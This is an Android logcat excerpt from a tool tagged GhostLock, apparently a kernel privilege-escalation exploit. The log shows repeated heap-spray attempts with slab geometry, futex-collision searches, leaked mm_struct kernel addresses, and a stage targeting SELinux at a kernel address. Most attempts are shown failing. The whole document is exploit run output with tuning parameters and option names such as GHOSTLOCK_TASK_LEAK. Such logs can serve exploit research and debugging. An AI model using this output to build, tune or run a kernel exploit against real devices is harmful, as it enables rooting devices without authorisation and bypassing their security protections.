+10-04 15:18:19.077  3147  3147 I GhostLock: PL| [-] slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 15:18:19.077  3147  3147 I GhostLock: PL| [-] owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 15:18:19.077  3147  3147 I GhostLock: PL| [-] prepare_kernel_page retry 3/12 +7912ms
+10-04 15:18:19.077  3147  3147 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 15:18:19.077  3147  3147 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 15:18:19.077  3147  3147 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +491ms
+10-04 15:18:19.077  3147  3147 I GhostLock: PL| [*] [spray] finding futex collisions... +1101ms
+10-04 15:18:19.077  3147  3147 I GhostLock: PL| [*] [spray] early collision screen 10/3 at 37%
+10-04 15:18:19.077  3147  3147 I GhostLock: PL| [*] [spray] futex collisions found +2268ms
+10-04 15:18:19.077  3147  3147 I GhostLock: PL| [*] [spray] mm_struct leaked=0xffffff804147d400 +2275ms
+10-04 15:18:19.077  3147  3147 I GhostLock: PL| [*] [spray] leaked=ffffff804147d400 slab_base=ffffff804147c000 frag_order=2
+10-04 15:18:19.077  3147  3147 I GhostLock: PL| [-] slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 15:18:19.077  3147  3147 I GhostLock: PL| [-] owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 15:18:19.077  3147  3147 I GhostLock: PL| [-] prepare_kernel_page retry 4/12 +10437ms
+10-04 15:18:19.077  3147  3147 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 15:18:19.077  3147  3147 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 15:18:19.077  3147  3147 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +486ms
+10-04 15:18:19.077  3147  3147 I GhostLock: PL| [*] [spray] finding futex collisions... +1099ms
+10-04 15:18:19.077  3147  3147 I GhostLock: PL| [*] [spray] early collision screen 10/3 at 37%
+10-04 15:18:19.077  3147  3147 I GhostLock: PL| [*] [spray] futex collisions found +2396ms
+10-04 15:18:19.077  3147  3147 I GhostLock: PL| [*] [spray] mm_struct leaked=0xffffff804147d400 +2401ms
+10-04 15:18:19.077  3147  3147 I GhostLock: PL| [*] [spray] leaked=ffffff804147d400 slab_base=ffffff804147c000 frag_order=2
+10-04 15:18:19.077  3147  3147 I GhostLock: PL| [-] slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 15:18:19.077  3147  3147 I GhostLock: PL| [-] owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 15:18:19.077  3147  3147 I GhostLock: PL| [-] prepare_kernel_page retry 5/12 +13063ms
+10-04 15:18:19.077  3147  3147 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 15:18:19.078  3147  3147 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 15:18:19.078  3147  3147 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +506ms
+10-04 15:18:19.078  3147  3147 I GhostLock: PL| [*] [spray] finding futex collisions... +1124ms
+10-04 15:18:19.078  3147  3147 I GhostLock: PL| [*] [spray] early collision screen 10/3 at 37%
+10-04 15:18:19.078  3147  3147 I GhostLock: PL| [*] [spray] futex collisions found +2380ms
+10-04 15:18:19.078  3147  3147 I GhostLock: PL| [*] [spray] mm_struct leaked=0xffffff804d5a4800 +2409ms
+10-04 15:18:19.078  3147  3147 I GhostLock: PL| [*] [spray] leaked=ffffff804d5a4800 slab_base=ffffff804d5a4000 frag_order=2
+10-04 15:18:19.078  3147  3147 I GhostLock: PL| [-] slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 15:18:19.078  3147  3147 I GhostLock: PL| [-] owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 15:18:19.078  3147  3147 I GhostLock: PL| [-] prepare_kernel_page retry 6/12 +15857ms
+10-04 15:18:19.078  3147  3147 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 15:18:19.078  3147  3147 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 15:18:19.078  3147  3147 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +484ms
+10-04 15:18:19.078  3147  3147 I GhostLock: PL| [*] [spray] finding futex collisions... +1091ms
+10-04 15:18:19.078  3147  3147 I GhostLock: PL| [*] [spray] early collision screen 15/3 at 37%
+10-04 15:18:19.078  3147  3147 I GhostLock: PL| [*] [spray] futex collisions found +2335ms
+10-04 15:18:19.078  3147  3147 I GhostLock: PL| [*] [spray] mm_struct leaked=0xffffff804598f000 +2368ms
+10-04 15:18:19.078  3147  3147 I GhostLock: PL| [*] [spray] leaked=ffffff804598f000 slab_base=ffffff804598c000 frag_order=2
+10-04 15:18:19.078  3147  3147 I GhostLock: PL| [-] slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 15:18:19.078  3147  3147 I GhostLock: PL| [-] owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 15:18:19.078  3147  3147 I GhostLock: PL| [-] prepare_kernel_page retry 7/12 +18446ms
+10-04 15:18:19.078  3147  3147 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 15:18:19.078  3147  3147 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 15:18:19.078  3147  3147 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +477ms
+10-04 15:18:19.078  3147  3147 I GhostLock: PL| [*] [spray] finding futex collisions... +1045ms
+10-04 15:18:19.078  3147  3147 I GhostLock: PL| [*] [spray] early collision screen 8/3 at 37%
+10-04 15:18:19.078  3147  3147 I GhostLock: PL| [*] [spray] futex collisions found +2191ms
+10-04 15:18:19.078  3147  3147 I GhostLock: PL| [*] [spray] mm_struct leaked=0xffffff804598d400 +2204ms
+10-04 15:18:19.078  3147  3147 I GhostLock: PL| [*] [spray] leaked=ffffff804598d400 slab_base=ffffff804598c000 frag_order=2
+10-04 15:18:19.078  3147  3147 I GhostLock: PL| [-] slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 15:18:19.078  3147  3147 I GhostLock: PL| [-] owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [-] prepare_kernel_page retry 8/12 +20880ms
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +459ms
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [*] [spray] finding futex collisions... +1052ms
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [*] [spray] early collision screen 8/3 at 37%
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [*] [spray] futex collisions found +2179ms
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [*] [spray] mm_struct leaked=0xffffff804598d400 +2192ms
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [*] [spray] leaked=ffffff804598d400 slab_base=ffffff804598c000 frag_order=2
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [-] slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [-] owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [-] prepare_kernel_page retry 9/12 +23288ms
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +463ms
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [*] [spray] finding futex collisions... +1039ms
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [*] [spray] early collision screen 8/3 at 37%
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [*] [spray] futex collisions found +2198ms
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [*] [spray] mm_struct leaked=0xffffff8047dee400 +2223ms
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [*] [spray] leaked=ffffff8047dee400 slab_base=ffffff8047dec000 frag_order=2
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [-] slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [-] owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [-] prepare_kernel_page retry 10/12 +25746ms
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +453ms
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [*] [spray] finding futex collisions... +1059ms
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [*] [spray] early collision screen 9/3 at 37%
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [*] [spray] futex collisions found +2227ms
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [*] [spray] mm_struct leaked=0xffffff8047defc00 +2254ms
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [*] [spray] leaked=ffffff8047defc00 slab_base=ffffff8047dec000 frag_order=2
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [-] slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [-] owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [-] prepare_kernel_page retry 11/12 +28225ms
+10-04 15:18:19.079  3147  3147 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +458ms
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [*] [spray] finding futex collisions... +1049ms
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [*] [spray] early collision screen 9/3 at 37%
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [*] [spray] futex collisions found +2202ms
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [*] [spray] mm_struct leaked=0xffffff8047defc00 +2224ms
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [*] [spray] leaked=ffffff8047defc00 slab_base=ffffff8047dec000 frag_order=2
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [-] slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [-] owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [-] prepare_kernel_page retry 12/12 +30780ms
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [-]   heap spray failed
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [-] W1: SELinux attempt 2 route failed; backing off
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [*] W1: SELinux attempt 3/3
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [*] === W1: SELinux === target=0xffffff8002d240f8 mode=1 leaf=0
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [*] [T+64742ms]   heap spray start
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +456ms
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [*] [spray] finding futex collisions... +1048ms
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [*] [spray] early collision screen 16/3 at 37%
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [*] [spray] futex collisions found +2231ms
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [*] [spray] mm_struct leaked=0xffffff8042720800 +2240ms
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [*] [spray] leaked=ffffff8042720800 slab_base=ffffff8042720000 frag_order=2
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [-] slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [-] owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [-] prepare_kernel_page retry 1/12 +2480ms
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +480ms
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [*] [spray] finding futex collisions... +1056ms
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [*] [spray] early collision screen 10/3 at 37%
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [*] [spray] futex collisions found +2210ms
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [*] [spray] mm_struct leaked=0xffffff8068e25800 +2263ms
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [*] [spray] leaked=ffffff8068e25800 slab_base=ffffff8068e24000 frag_order=2
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [-] slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [-] owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 15:18:19.080  3147  3147 I GhostLock: PL| [-] prepare_kernel_page retry 2/12 +4960ms
+10-04 15:18:19.081  3147  3147 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 15:18:19.081  3147  3147 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 15:18:19.081  3147  3147 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +448ms
+10-04 15:18:19.081  3147  3147 I GhostLock: PL| [*] [spray] finding futex collisions... +1016ms
+10-04 15:18:19.081  3147  3147 I GhostLock: PL| [*] [spray] early collision screen 10/3 at 37%
+10-04 15:18:19.081  3147  3147 I GhostLock: PL| [*] [spray] futex collisions found +2178ms
+10-04 15:18:19.081  3147  3147 I GhostLock: PL| [*] [spray] mm_struct leaked=0xffffff8042723000 +2189ms
+10-04 15:18:19.081  3147  3147 I GhostLock: PL| [*] [spray] leaked=ffffff8042723000 slab_base=ffffff8042720000 frag_order=2
+10-04 15:18:19.081  3147  3147 I GhostLock: PL| [-] slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 15:18:19.081  3147  3147 I GhostLock: PL| [-] owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 15:18:19.081  3147  3147 I GhostLock: PL| [-] prepare_kernel_page retry 3/12 +7378ms
+10-04 15:18:19.081  3147  3147 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 15:18:19.081  3147  3147 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 15:18:19.081  3147  3147 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +462ms
+10-04 15:18:19.081  3147  3147 I GhostLock: PL| [*] [spray] finding futex collisions... +1048ms
+10-04 15:18:19.081  3147  3147 I GhostLock: PL| [*] [spray] early collision screen 12/3 at 37%
+10-04 15:18:19.081  3147  3147 I GhostLock: PL| [*] [spray] futex collisions found +2204ms
+10-04 15:18:19.081  3147  3147 I GhostLock: PL| [*] [spray] mm_struct leaked=0xffffff8042722400 +2211ms
+10-04 15:18:19.081  3147  3147 I GhostLock: PL| [*] [spray] leaked=ffffff8042722400 slab_base=ffffff8042720000 frag_order=2
+10-04 15:18:19.081  3147  3147 I GhostLock: PL| [-] slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 15:18:19.081  3147  3147 I GhostLock: PL| [-] owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 15:18:19.081  3147  3147 I GhostLock: PL| [-] prepare_kernel_page retry 4/12 +9955ms
+10-04 15:18:19.081  3147  3147 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 15:18:19.081  3147  3147 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 15:18:19.081  3147  3147 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +443ms
+10-04 15:18:19.081  3147  3147 I GhostLock: PL| [*] [spray] finding futex collisions... +1026ms
+10-04 15:18:19.081  3147  3147 I GhostLock: PL| [*] [spray] early collision screen 12/3 at 37%
+10-04 15:18:19.081  3147  3147 I GhostLock: PL| [*] [spray] futex collisions found +2194ms
+10-04 15:18:19.081  3147  3147 I GhostLock: PL| [*] [spray] mm_struct leaked=0xffffff8045a53800 +2204ms
+10-04 15:18:19.081  3147  3147 I GhostLock: PL| [*] [spray] leaked=ffffff8045a53800 slab_base=ffffff8045a50000 frag_order=2
+10-04 15:18:19.081  3147  3147 I GhostLock: PL| [-] slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [-] owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [-] prepare_kernel_page retry 5/12 +12391ms
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +463ms
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [*] [spray] finding futex collisions... +1030ms
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [*] [spray] early collision screen 10/3 at 37%
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [*] [spray] futex collisions found +2223ms
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [*] [spray] mm_struct leaked=0xffffff80686b4800 +2280ms
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [*] [spray] leaked=ffffff80686b4800 slab_base=ffffff80686b4000 frag_order=2
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [-] slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [-] owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [-] prepare_kernel_page retry 6/12 +14903ms
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +457ms
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [*] [spray] finding futex collisions... +1035ms
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [*] [spray] early collision screen 6/3 at 37%
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [*] [spray] futex collisions found +2213ms
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [*] [spray] mm_struct leaked=0xffffff8041860800 +2225ms
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [*] [spray] leaked=ffffff8041860800 slab_base=ffffff8041860000 frag_order=2
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [-] slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [-] owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [-] prepare_kernel_page retry 7/12 +17365ms
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +463ms
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [*] [spray] finding futex collisions... +1046ms
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [*] [spray] early collision screen 12/3 at 37%
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [*] [spray] futex collisions found +2209ms
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [*] [spray] mm_struct leaked=0xffffff8041863800 +2217ms
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [*] [spray] leaked=ffffff8041863800 slab_base=ffffff8041860000 frag_order=2
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [-] slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [-] owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 15:18:19.082  3147  3147 I GhostLock: PL| [-] prepare_kernel_page retry 8/12 +19951ms
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +437ms
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [*] [spray] finding futex collisions... +1008ms
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [*] [spray] early collision screen 16/3 at 37%
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [*] [spray] futex collisions found +2174ms
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [*] [spray] mm_struct leaked=0xffffff8038d0e000 +2256ms
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [*] [spray] leaked=ffffff8038d0e000 slab_base=ffffff8038d0c000 frag_order=2
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [-] slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [-] owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [-] prepare_kernel_page retry 9/12 +22451ms
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +467ms
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [*] [spray] finding futex collisions... +1037ms
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [*] [spray] early collision screen 12/3 at 37%
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [*] [spray] futex collisions found +2257ms
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [*] [spray] mm_struct leaked=0xffffff8038d0d400 +2332ms
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [*] [spray] leaked=ffffff8038d0d400 slab_base=ffffff8038d0c000 frag_order=2
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [-] slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [-] owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [-] prepare_kernel_page retry 10/12 +25030ms
